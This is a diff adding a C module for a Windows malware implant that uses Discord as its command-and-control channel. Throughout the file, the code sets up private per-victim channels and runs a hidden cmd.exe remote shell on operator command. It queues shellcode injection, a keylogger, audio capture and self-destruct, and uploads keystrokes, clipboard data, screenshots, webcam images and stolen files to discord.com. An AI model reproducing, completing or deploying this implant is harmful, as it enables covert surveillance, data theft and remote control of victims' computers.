@@ -1,0 +1,770 @@
+#include "mod_discord.h"
+#include "c2_cmd.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#ifdef _WIN32
+#include <windows.h>
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+
+#define DC_TOKEN         "{{ mod.bot_token | default('') }}"
+#define DC_GUILD         "{{ mod.guild_id | default('0') }}"
+#define DC_OPERATOR_ROLE "{{ mod.operator_role_id | default('') }}"
+#define DC_BOUNDARY      "DCBnd8b4f6a1e"
+
+#define PERM_VIEW_CHANNEL         0x0000000000000400ULL
+#define PERM_SEND_MESSAGES        0x0000000000000800ULL
+#define PERM_READ_MESSAGE_HISTORY 0x0000000000010000ULL
+#define PERM_ATTACH_FILES         0x0000000000008000ULL
+
+static char g_dc_ch_general[24]     = {0};
+static char g_dc_ch_shell[24]       = {0};
+static char g_dc_ch_keylog[24]      = {0};
+static char g_dc_ch_screenshots[24] = {0};
+static char g_dc_ch_audio[24]       = {0};
+static char g_dc_ch_files[24]       = {0};
+static char g_dc_category[24]       = {0};
+static char g_dc_bot_id[24]         = {0};
+static long long g_dc_last_msg      = 0;
+
+static char g_shell_cwd[MAX_PATH] = {0};
+
+static char *dc_http_raw(const char *path,
+                          const void *body, DWORD body_len,
+                          const char *ct_narrow) {
+    wchar_t wpath[512];
+    MultiByteToWideChar(CP_UTF8, 0, path, -1, wpath, 512);
+
+    HINTERNET hSess = WinHttpOpen(L"WinHTTP/1.0",
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+        WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSess) return NULL;
+
+    HINTERNET hConn = WinHttpConnect(hSess, L"discord.com",
+        INTERNET_DEFAULT_HTTPS_PORT, 0);
+    if (!hConn) { WinHttpCloseHandle(hSess); return NULL; }
+
+    HINTERNET hReq = WinHttpOpenRequest(hConn,
+        body ? L"POST" : L"GET",
+        wpath, NULL, WINHTTP_NO_REFERER,
+        WINHTTP_DEFAULT_ACCEPT_TYPES, WINHTTP_FLAG_SECURE);
+    if (!hReq) {
+        WinHttpCloseHandle(hConn);
+        WinHttpCloseHandle(hSess);
+        return NULL;
+    }
+
+    char hdr[512];
+    if (body) {
+        if (ct_narrow)
+            snprintf(hdr, sizeof(hdr),
+                "Authorization: Bot " DC_TOKEN "\r\n%s", ct_narrow);
+        else
+            snprintf(hdr, sizeof(hdr),
+                "Authorization: Bot " DC_TOKEN "\r\n"
+                "Content-Type: application/json\r\n");
+    } else {
+        snprintf(hdr, sizeof(hdr), "Authorization: Bot " DC_TOKEN "\r\n");
+    }
+
+    wchar_t whdr[512];
+    MultiByteToWideChar(CP_UTF8, 0, hdr, -1, whdr, 512);
+
+    BOOL ok;
+    if (body) {
+        ok = WinHttpSendRequest(hReq, whdr, (DWORD)-1L,
+            (LPVOID)body, body_len, body_len, 0);
+    } else {
+        ok = WinHttpSendRequest(hReq, whdr, (DWORD)-1L,
+            WINHTTP_NO_REQUEST_DATA, 0, 0, 0);
+    }
+
+    if (!ok || !WinHttpReceiveResponse(hReq, NULL)) {
+        WinHttpCloseHandle(hReq);
+        WinHttpCloseHandle(hConn);
+        WinHttpCloseHandle(hSess);
+        return NULL;
+    }
+
+    char *buf = NULL;
+    DWORD total = 0, avail = 0;
+    while (WinHttpQueryDataAvailable(hReq, &avail) && avail > 0) {
+        char *tmp = (char *)realloc(buf, total + avail + 1);
+        if (!tmp) break;
+        buf = tmp;
+        DWORD nread = 0;
+        WinHttpReadData(hReq, buf + total, avail, &nread);
+        total += nread;
+        buf[total] = '\0';
+    }
+
+    WinHttpCloseHandle(hReq);
+    WinHttpCloseHandle(hConn);
+    WinHttpCloseHandle(hSess);
+    return buf; 
+}
+
+static int dc_json_str(const char *json, const char *key, char *out, int outmax) {
+    char pat[64];
+    snprintf(pat, sizeof(pat), "\"%s\":", key);
+    char *s = strstr(json, pat);
+    if (!s) return 0;
+    s += strlen(pat);
+    while (*s == ' ' || *s == '\t') s++;
+    if (*s != '"') return 0;
+    s++;
+    int i = 0;
+    while (*s && i < outmax - 1) {
+        if (*s == '\\' && *(s + 1)) {
+            s++;
+            if      (*s == 'n') out[i++] = '\n';
+            else if (*s == 't') out[i++] = '\t';
+            else                out[i++] = *s;
+            s++;
+        } else if (*s == '"') {
+            break;
+        } else {
+            out[i++] = *s++;
+        }
+    }
+    out[i] = '\0';
+    return i;
+}
+
+static int dc_json_escape(const char *src, int srclen, char *dst, int dstmax) {
+    int j = 0;
+    for (int i = 0; i < srclen && j < dstmax - 4; i++) {
+        unsigned char c = (unsigned char)src[i];
+        if      (c == '"')  { dst[j++] = '\\'; dst[j++] = '"';  }
+        else if (c == '\\') { dst[j++] = '\\'; dst[j++] = '\\'; }
+        else if (c == '\n') { dst[j++] = '\\'; dst[j++] = 'n';  }
+        else if (c == '\r') {  }
+        else if (c < 0x20)  {  }
+        else                { dst[j++] = (char)c; }
+    }
+    dst[j] = '\0';
+    return j;
+}
+
+static int dc_create_channel(const char *name, int type, const char *parent_id,
+                              unsigned long long role_allow,
+                              unsigned long long role_deny,
+                              char *out_id, int out_id_max) {
+    char body[2048];
+    const char *role_id = DC_OPERATOR_ROLE;
+
+    if (role_id[0] != '\0') {
+
+        char everyone_id[32];
+        snprintf(everyone_id, sizeof(everyone_id), "%s", DC_GUILD);
+
+        char perm_json[1024];
+        snprintf(perm_json, sizeof(perm_json),
+            "\"permission_overwrites\":["
+              "{"
+                "\"id\":\"%s\","      
+                "\"type\":0,"
+                "\"allow\":\"0\","
+                "\"deny\":\"%llu\""   
+              "},"
+              "{"
+                "\"id\":\"%s\","      
+                "\"type\":0,"
+                "\"allow\":\"%llu\"," 
+                "\"deny\":\"%llu\""   
+              "}"
+            "]",
+            everyone_id, PERM_VIEW_CHANNEL,
+            role_id, role_allow, role_deny);
+
+        if (parent_id && parent_id[0])
+            snprintf(body, sizeof(body),
+                "{\"name\":\"%s\",\"type\":%d,\"parent_id\":\"%s\",%s}",
+                name, type, parent_id, perm_json);
+        else
+            snprintf(body, sizeof(body),
+                "{\"name\":\"%s\",\"type\":%d,%s}",
+                name, type, perm_json);
+
+    } else {
+
+        if (parent_id && parent_id[0])
+            snprintf(body, sizeof(body),
+                "{\"name\":\"%s\",\"type\":%d,\"parent_id\":\"%s\"}",
+                name, type, parent_id);
+        else
+            snprintf(body, sizeof(body),
+                "{\"name\":\"%s\",\"type\":%d}",
+                name, type);
+    }
+
+    char path[128];
+    snprintf(path, sizeof(path), "/api/v10/guilds/" DC_GUILD "/channels");
+
+    char *resp = dc_http_raw(path, body, (DWORD)strlen(body), NULL);
+    if (!resp) return 0;
+
+    int ok = dc_json_str(resp, "id", out_id, out_id_max);
+    free(resp);
+    return ok > 0;
+}
+
+void dc_send_message(const char *channel_id, const char *text) {
+    if (!text || !text[0] || !channel_id || !channel_id[0]) return;
+
+    int text_len = (int)strlen(text);
+    int esc_max  = text_len * 2 + 1;
+    char *esc    = (char *)malloc(esc_max);
+    if (!esc) return;
+    int esc_len  = dc_json_escape(text, text_len, esc, esc_max);
+
+    int pos   = 0;
+    int chunk = 1900; 
+    while (pos < esc_len) {
+        int remaining = esc_len - pos;
+        int send_len  = (remaining < chunk) ? remaining : chunk;
+
+        if (send_len < remaining && send_len > 0 &&
+            esc[pos + send_len - 1] == '\\')
+            send_len--;
+
+        char *body = (char *)malloc(send_len + 64);
+        if (!body) break;
+
+        char saved = esc[pos + send_len];
+        esc[pos + send_len] = '\0';
+        snprintf(body, send_len + 64, "{\"content\":\"%s\"}", esc + pos);
+        esc[pos + send_len] = saved;
+
+        char path_buf[128];
+        snprintf(path_buf, sizeof(path_buf),
+            "/api/v10/channels/%s/messages", channel_id);
+
+        char *r = dc_http_raw(path_buf, body, (DWORD)strlen(body), NULL);
+        if (r) free(r);
+        free(body);
+
+        pos += send_len;
+        if (pos < esc_len) Sleep(500); 
+    }
+
+    free(esc);
+}
+
+static char *dc_upload_file(const char *channel_id,
+                             const char *filename,
+                             const char *mime_type,
+                             const unsigned char *data, int datalen,
+                             const char *caption) {
+    char pre[1024];
+    int prelen;
+
+    if (caption && caption[0]) {
+        char cap[512] = {0};
+        strncpy(cap, caption, 500);
+        prelen = snprintf(pre, sizeof(pre),
+            "--%s\r\n"
+            "Content-Disposition: form-data; name=\"content\"\r\n\r\n"
+            "%s\r\n"
+            "--%s\r\n"
+            "Content-Disposition: form-data; name=\"files[0]\"; filename=\"%s\"\r\n"
+            "Content-Type: %s\r\n\r\n",
+            DC_BOUNDARY, cap, DC_BOUNDARY, filename, mime_type);
+    } else {
+        prelen = snprintf(pre, sizeof(pre),
+            "--%s\r\n"
+            "Content-Disposition: form-data; name=\"files[0]\"; filename=\"%s\"\r\n"
+            "Content-Type: %s\r\n\r\n",
+            DC_BOUNDARY, filename, mime_type);
+    }
+
+    char post[64];
+    int postlen = snprintf(post, sizeof(post), "\r\n--%s--\r\n", DC_BOUNDARY);
+
+    int total = prelen + datalen + postlen;
+    char *body = (char *)malloc(total);
+    if (!body) return NULL;
+    memcpy(body,               pre,  prelen);
+    memcpy(body + prelen,      data, datalen);
+    memcpy(body + prelen + datalen, post, postlen);
+
+    char ct[128];
+    snprintf(ct, sizeof(ct),
+        "Content-Type: multipart/form-data; boundary=%s\r\n", DC_BOUNDARY);
+
+    char path[128];
+    snprintf(path, sizeof(path), "/api/v10/channels/%s/messages", channel_id);
+
+    char *resp = dc_http_raw(path, body, (DWORD)total, ct);
+    free(body);
+    return resp; 
+}
+
+static int dc_setup_channels(const char *hostname, const char *username) {
+
+    char *me = dc_http_raw("/api/v10/users/@me", NULL, 0, NULL);
+    if (me) {
+        dc_json_str(me, "id", g_dc_bot_id, sizeof(g_dc_bot_id));
+        free(me);
+    }
+
+    char cat_name[128];
+    snprintf(cat_name, sizeof(cat_name), "%.30s-%.30s", hostname, username);
+    for (char *p = cat_name; *p; p++) {
+        if (*p == ' ')                    *p = '-';
+        else if (*p >= 'A' && *p <= 'Z') *p += 32;
+    }
+
+    unsigned long long cat_allow = PERM_VIEW_CHANNEL;
+    unsigned long long cat_deny  = 0ULL;
+
+    if (!dc_create_channel(cat_name, 4, NULL,
+                           cat_allow, cat_deny,
+                           g_dc_category, sizeof(g_dc_category)))
+        return 0;
+    Sleep(300);
+
+    unsigned long long rw_allow = PERM_VIEW_CHANNEL
+                                | PERM_SEND_MESSAGES
+                                | PERM_READ_MESSAGE_HISTORY
+                                | PERM_ATTACH_FILES;
+    unsigned long long rw_deny  = 0ULL;
+
+    unsigned long long ro_allow = PERM_VIEW_CHANNEL
+                                | PERM_READ_MESSAGE_HISTORY;
+    unsigned long long ro_deny  = PERM_SEND_MESSAGES | PERM_ATTACH_FILES;
+
+    struct {
+        const char        *name;
+        char              *id;
+        int                sz;
+        unsigned long long allow;
+        unsigned long long deny;
+    } ch[] = {
+        { "general",     g_dc_ch_general,     (int)sizeof(g_dc_ch_general),     rw_allow, rw_deny },
+        { "shell",       g_dc_ch_shell,       (int)sizeof(g_dc_ch_shell),       ro_allow, ro_deny },
+        { "keylog",      g_dc_ch_keylog,      (int)sizeof(g_dc_ch_keylog),      ro_allow, ro_deny },
+        { "screenshots", g_dc_ch_screenshots, (int)sizeof(g_dc_ch_screenshots), ro_allow, ro_deny },
+        { "audio",       g_dc_ch_audio,       (int)sizeof(g_dc_ch_audio),       ro_allow, ro_deny },
+        { "files",       g_dc_ch_files,       (int)sizeof(g_dc_ch_files),       ro_allow, ro_deny },
+    };
+
+    for (int i = 0; i < 6; i++) {
+        dc_create_channel(ch[i].name, 0, g_dc_category,
+                          ch[i].allow, ch[i].deny,
+                          ch[i].id, ch[i].sz);
+        Sleep(300);
+    }
+
+    return g_dc_ch_general[0] != '\0';
+}
+
+void dc_shell_exec(const char *cmd) {
+    if (!cmd || !cmd[0]) {
+        dc_send_message(g_dc_ch_shell, "[shell] empty command");
+        return;
+    }
+
+    if (!g_shell_cwd[0]) {
+        char *s = getenv("SYSTEMROOT");
+        if (s) strncpy(g_shell_cwd, s, MAX_PATH - 1);
+        else   GetSystemDirectoryA(g_shell_cwd, MAX_PATH);
+    }
+
+    if ((_strnicmp(cmd, "cd ", 3) == 0 || _strnicmp(cmd, "cd\\", 3) == 0) &&
+        cmd[2] != '\0') {
+        const char *target = cmd + 3;
+        while (*target == ' ') target++;
+        if (!target[0]) {
+            char msg[MAX_PATH + 16];
+            snprintf(msg, sizeof(msg), "[cwd] %s", g_shell_cwd);
+            dc_send_message(g_dc_ch_shell, msg);
+            return;
+        }
+
+        char full[MAX_PATH];
+        if (target[0] == '\\' || (target[0] && target[1] == ':'))
+            strncpy(full, target, MAX_PATH - 1);
+        else
+            snprintf(full, MAX_PATH, "%s\\%s", g_shell_cwd, target);
+
+        DWORD attr = GetFileAttributesA(full);
+        if (attr != INVALID_FILE_ATTRIBUTES && (attr & FILE_ATTRIBUTE_DIRECTORY)) {
+            char canon[MAX_PATH], prev[MAX_PATH];
+            GetCurrentDirectoryA(MAX_PATH, prev);
+            SetCurrentDirectoryA(g_shell_cwd);
+            GetFullPathNameA(target, MAX_PATH, canon, NULL);
+            SetCurrentDirectoryA(prev);
+            strncpy(g_shell_cwd, canon, MAX_PATH - 1);
+            char msg[MAX_PATH + 16];
+            snprintf(msg, sizeof(msg), "[cwd] %s", g_shell_cwd);
+            dc_send_message(g_dc_ch_shell, msg);
+        } else {
+            char msg[MAX_PATH + 32];
+            snprintf(msg, sizeof(msg), "[shell] not a directory: %s", full);
+            dc_send_message(g_dc_ch_shell, msg);
+        }
+        return;
+    }
+
+    char cmdline[1024];
+    snprintf(cmdline, sizeof(cmdline), "cmd.exe /c %s", cmd);
+
+    HANDLE pipe_r, pipe_w;
+    SECURITY_ATTRIBUTES sa = { sizeof(sa), NULL, TRUE };
+    if (!CreatePipe(&pipe_r, &pipe_w, &sa, 0)) {
+        dc_send_message(g_dc_ch_shell, "[shell] pipe failed");
+        return;
+    }
+    SetHandleInformation(pipe_r, HANDLE_FLAG_INHERIT, 0);
+
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+    memset(&si, 0, sizeof(si));
+    si.cb          = sizeof(si);
+    si.dwFlags     = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    si.hStdOutput  = pipe_w;
+    si.hStdError   = pipe_w;
+    si.hStdInput   = GetStdHandle(STD_INPUT_HANDLE);
+
+    BOOL ok = CreateProcessA(NULL, cmdline, NULL, NULL, TRUE,
+                             CREATE_NO_WINDOW, NULL, g_shell_cwd, &si, &pi);
+    CloseHandle(pipe_w);
+
+    if (!ok) {
+        CloseHandle(pipe_r);
+        dc_send_message(g_dc_ch_shell, "[shell] CreateProcess failed");
+        return;
+    }
+
+    char *out    = NULL;
+    DWORD total  = 0;
+    DWORD deadline = GetTickCount() + 15000;
+    while (1) {
+        DWORD avail = 0;
+        if (!PeekNamedPipe(pipe_r, NULL, 0, NULL, &avail, NULL)) break;
+        if (avail > 0) {
+            char *tmp = (char *)realloc(out, total + avail + 1);
+            if (!tmp) break;
+            out = tmp;
+            DWORD nread = 0;
+            ReadFile(pipe_r, out + total, avail, &nread, NULL);
+            total += nread;
+        } else {
+            if (WaitForSingleObject(pi.hProcess, 0) == WAIT_OBJECT_0) break;
+            if (GetTickCount() > deadline) break;
+            Sleep(10);
+        }
+    }
+
+    {
+        DWORD avail = 0;
+        while (PeekNamedPipe(pipe_r, NULL, 0, NULL, &avail, NULL) && avail > 0) {
+            char *tmp = (char *)realloc(out, total + avail + 1);
+            if (!tmp) break;
+            out = tmp;
+            DWORD nread = 0;
+            ReadFile(pipe_r, out + total, avail, &nread, NULL);
+            total += nread;
+        }
+    }
+
+    CloseHandle(pipe_r);
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+
+    if (!out || total == 0) {
+        dc_send_message(g_dc_ch_shell, "[shell] (no output)");
+        free(out);
+        return;
+    }
+    out[total] = '\0';
+
+    int wrapped_len = (int)total + 16;
+    char *wrapped = (char *)malloc(wrapped_len);
+    if (wrapped) {
+        snprintf(wrapped, wrapped_len, "```\n%s\n```", out);
+        dc_send_message(g_dc_ch_shell, wrapped);
+        free(wrapped);
+    } else {
+        dc_send_message(g_dc_ch_shell, out);
+    }
+    free(out);
+}
+
+static void dc_send_text_data(const char *channel_id, const char *tag,
+                               const unsigned char *data, int len) {
+    int pos   = 0;
+    int chunk = 1400;
+    int first = 1;
+
+    while (pos < len) {
+        int remaining = len - pos;
+        int send_len  = (remaining < chunk) ? remaining : chunk;
+        char *msg = (char *)malloc(send_len + 80);
+        if (!msg) break;
+
+        int off = 0;
+        if (first) {
+            off = snprintf(msg, 80, "**[%s]**\n```\n", tag);
+            first = 0;
+        } else {
+            memcpy(msg, "```\n", 4);
+            off = 4;
+        }
+        memcpy(msg + off, data + pos, send_len);
+        off += send_len;
+        memcpy(msg + off, "\n```", 4);
+        msg[off + 4] = '\0';
+
+        dc_send_message(channel_id, msg);
+        free(msg);
+        pos += send_len;
+        if (pos < len) Sleep(600);
+    }
+
+    if (first) {
+        char hdr[64];
+        snprintf(hdr, sizeof(hdr), "**[%s]** (empty)", tag);
+        dc_send_message(channel_id, hdr);
+    }
+}
+
+void dc_exfil_hook(const char *tag, const unsigned char *data, int len) {
+    if (!tag || !data || len <= 0) return;
+    if (strcmp(tag, "IDENT") == 0) return;
+
+    if (strcmp(tag, "KEYLOG") == 0 || strcmp(tag, "CLIPBOARD") == 0) {
+        dc_send_text_data(g_dc_ch_keylog, tag, data, len);
+        return;
+    }
+
+    if (strcmp(tag, "RECON") == 0) {
+        dc_send_text_data(g_dc_ch_general, tag, data, len);
+        return;
+    }
+
+    if (strcmp(tag, "SCREENSHOT") == 0 || strcmp(tag, "WEBCAM") == 0 ||
+        strcmp(tag, "CLIPBOARD_IMG") == 0) {
+        if (!g_dc_ch_screenshots[0]) return;
+        int is_jpeg  = (len > 1 && data[0] == 0xFF && data[1] == 0xD8);
+        const char *ext  = is_jpeg ? ".jpg"        : ".bmp";
+        const char *mime = is_jpeg ? "image/jpeg"  : "image/bmp";
+        char fname[64];
+        snprintf(fname, sizeof(fname), "%s%s", tag, ext);
+        char caption[80];
+        snprintf(caption, sizeof(caption), "📸 %s (%d KB)", tag, len / 1024);
+        char *r = dc_upload_file(g_dc_ch_screenshots, fname, mime, data, len, caption);
+        if (r) free(r);
+        return;
+    }
+
+    if (strcmp(tag, "AUDIO") == 0) {
+        if (!g_dc_ch_audio[0]) return;
+        char *r = dc_upload_file(g_dc_ch_audio,
+            "audio.wav", "audio/wav", data, len, "🎤 Audio Recording");
+        if (r) free(r);
+        return;
+    }
+
+    if (strcmp(tag, "FILE") == 0) {
+        if (!g_dc_ch_files[0]) return;
+        const char *nl = (const char *)memchr(data, '\n', len < 256 ? len : 256);
+        char fname[80] = "exfil_file.bin";
+        const unsigned char *file_data = data;
+        int file_len = len;
+        if (nl) {
+            int path_len = (int)(nl - (const char *)data);
+            const char *sep = NULL;
+            for (int i = path_len - 1; i >= 0; i--) {
+                if (((const char *)data)[i] == '\\' ||
+                    ((const char *)data)[i] == '/') {
+                    sep = (const char *)data + i + 1;
+                    break;
+                }
+            }
+            const char *base = sep ? sep : (const char *)data;
+            int blen = sep ? (path_len - (int)(sep - (const char *)data)) : path_len;
+            if (blen > 0 && blen < (int)sizeof(fname) - 1) {
+                memcpy(fname, base, blen);
+                fname[blen] = '\0';
+            }
+            file_data = (const unsigned char *)nl + 1;
+            file_len  = len - path_len - 1;
+        }
+        char caption[128];
+        snprintf(caption, sizeof(caption), "📁 %s (%d KB)", fname, file_len / 1024);
+        char *r = dc_upload_file(g_dc_ch_files, fname,
+            "application/octet-stream", file_data, file_len, caption);
+        if (r) free(r);
+        return;
+    }
+
+    if (!g_dc_ch_files[0]) return;
+    char fname[64];
+    snprintf(fname, sizeof(fname), "%s.bin", tag);
+    char *r = dc_upload_file(g_dc_ch_files, fname,
+        "application/octet-stream", data, len, tag);
+    if (r) free(r);
+}
+
+void dc_poll_commands(void) {
+    if (!g_dc_ch_general[0]) return;
+
+    char path[256];
+    if (g_dc_last_msg > 0)
+        snprintf(path, sizeof(path),
+            "/api/v10/channels/%s/messages?after=%lld&limit=10",
+            g_dc_ch_general, g_dc_last_msg);
+    else
+        snprintf(path, sizeof(path),
+            "/api/v10/channels/%s/messages?limit=1",
+            g_dc_ch_general);
+
+    char *resp = dc_http_raw(path, NULL, 0, NULL);
+    if (!resp) return;
+
+    {
+        char *s = resp;
+        while ((s = strstr(s, "\"id\":\"")) != NULL) {
+            long long v = 0;
+            sscanf(s + 6, "%lld", &v);
+            if (v > g_dc_last_msg) g_dc_last_msg = v;
+            s += 6;
+        }
+    }
+
+    char *scan = resp;
+    while ((scan = strstr(scan, "\"content\":\"")) != NULL) {
+        char *cs = scan + 11;
+        char *ce = cs;
+        while (*ce && !(*ce == '"' && *(ce - 1) != '\\')) ce++;
+        int clen = (int)(ce - cs);
+
+        int is_bot = 0;
+        {
+            int lb = (int)(scan - resp);
+            if (lb > 500) lb = 500;
+            char *region   = scan - lb;
+            char *last_bot = NULL;
+            char *s        = region;
+            while (s < scan) {
+                char *f = strstr(s, "\"bot\":");
+                if (!f || f >= scan) break;
+                last_bot = f;
+                s = f + 1;
+            }
+            if (!last_bot) {
+                char *after_end     = ce + 500;
+                char *next_content  = strstr(ce + 1, "\"content\":\"");
+                if (next_content && next_content < after_end) after_end = next_content;
+                char *f = strstr(ce, "\"bot\":");
+                if (f && f < after_end) last_bot = f;
+            }
+            if (last_bot) {
+                char *bv = last_bot + 6;
+                while (*bv == ' ') bv++;
+                if (strncmp(bv, "true", 4) == 0) is_bot = 1;
+            }
+        }
+
+        if (!is_bot && clen > 0 && clen < 512) {
+            char cmd[512] = {0};
+            strncpy(cmd, cs, clen);
+
+            char *cmdp = (cmd[0] == '/') ? cmd + 1 : cmd;
+
+            if (strncmp(cmdp, "shell ", 6) == 0) {
+                dc_shell_exec(cmdp + 6);
+            } else if (strcmp(cmdp, "shell") == 0) {
+                char msg[MAX_PATH + 16];
+                snprintf(msg, sizeof(msg), "[cwd] %s",
+                    g_shell_cwd[0] ? g_shell_cwd : "(not set)");
+                dc_send_message(g_dc_ch_shell, msg);
+            } else if (strncmp(cmdp, "exfil ", 6) == 0) {
+
+                const char *fpath = cmdp + 6;
+                while (*fpath == ' ') fpath++;
+                if (fpath[0]) {
+                    char compound[512];
+                    snprintf(compound, sizeof(compound), "file_exfil_path:%s", fpath);
+                    c2_cmd_set(compound);
+                } else {
+                    dc_send_message(g_dc_ch_general, "[exfil] usage: /exfil <file_path>");
+                }
+            } else if (strncmp(cmdp, "inject ", 7) == 0) {
+
+                const char *sc = cmdp + 7;
+                while (*sc == ' ') sc++;
+                if (sc[0]) {
+                    char compound[4096];
+                    snprintf(compound, sizeof(compound), "process_inject:%s", sc);
+                    c2_cmd_set(compound);
+                    dc_send_message(g_dc_ch_general, "[inject] shellcode queued");
+                } else {
+                    dc_send_message(g_dc_ch_general, "[inject] usage: /inject <base64_shellcode>");
+                }
+            } else if (strcmp(cmdp, "keylogger") == 0) {
+                c2_cmd_set("keylogger");
+                dc_send_message(g_dc_ch_general, "[keylogger] Started logging keystrokes");
+            } else if (strcmp(cmdp, "selfdestruct") == 0) {
+                dc_send_message(g_dc_ch_general, "[!] Self-destruct initiated...");
+                c2_cmd_set("selfdestruct");
+            } else if (strcmp(cmdp, "audio") == 0) {
+                c2_cmd_set("audio");
+                dc_send_message(g_dc_ch_general, "[audio] Recording 10 seconds...");
+            } else {
+            }
+        }
+
+        scan = ce + 1;
+    }
+
+    free(resp);
+}
+
+#endif 
+
+int mod_discord_init(void) {
+#ifdef _WIN32
+    if (DC_TOKEN[0] == '\0') return 0; 
+
+    char hostname[64] = "unknown";
+    char username[64] = "unknown";
+    DWORD sz;
+    sz = (DWORD)sizeof(hostname); GetComputerNameA(hostname, &sz);
+    sz = (DWORD)sizeof(username); GetUserNameA(username, &sz);
+
+    if (!dc_setup_channels(hostname, username)) return 0;
+
+    char msg[512];
+    if (DC_OPERATOR_ROLE[0] != '\0') {
+        snprintf(msg, sizeof(msg),
+            "**:satellite: Implant Connected**\n"
+            "```\nHost: %s\nUser: %s\n```\n"
+            "*Channels are private — only operator role can see them.*",
+            hostname, username);
+    } else {
+        snprintf(msg, sizeof(msg),
+            "**:satellite: Implant Connected**\n"
+            "```\nHost: %s\nUser: %s\n```",
+            hostname, username);
+    }
+    dc_send_message(g_dc_ch_general, msg);
+#endif
+    return 0;
+}
+
+void mod_discord_cleanup(void) {}
+
+int mod_discord_tick(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    if (DC_TOKEN[0] != '\0') dc_poll_commands();
+#endif
+    return 0;
+}
